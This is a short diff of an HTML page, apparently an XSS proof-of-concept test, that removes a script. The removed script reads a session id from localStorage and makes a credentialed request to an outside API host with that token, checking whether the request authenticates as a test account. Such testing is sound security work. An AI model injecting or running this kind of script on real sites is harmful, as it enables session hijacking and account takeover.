@@ -8,29 +8,4 @@
       document.body.dataset.petezahXss = 'executed';
     </script>
   </body>
-  <script>
-(async () => {
-  const sid = localStorage.getItem("pz_sid");
-  const headers = { "X-PZ-Svg": "1" };
-  if (sid) headers["X-PZ-Session"] = sid;
-
-  try {
-    const r = await fetch("https://oeo.1stdatalink.com/api/me", {
-      credentials: "include",
-      headers,
-      cache: "no-store"
-    });
-    const d = await r.json().catch(() => ({}));
-
-    document.body.textContent = JSON.stringify({
-      sidInCdnStorage: !!sid,
-      authenticatedAsTestAccount: !!d.user,
-      apiReturnedSignedSid: typeof d.sid === "string",
-      status: r.status
-    }, null, 2);
-  } catch (e) {
-    document.body.textContent = `Request failed: ${e.name}`;
-  }
-})();
-</script>
 </html>
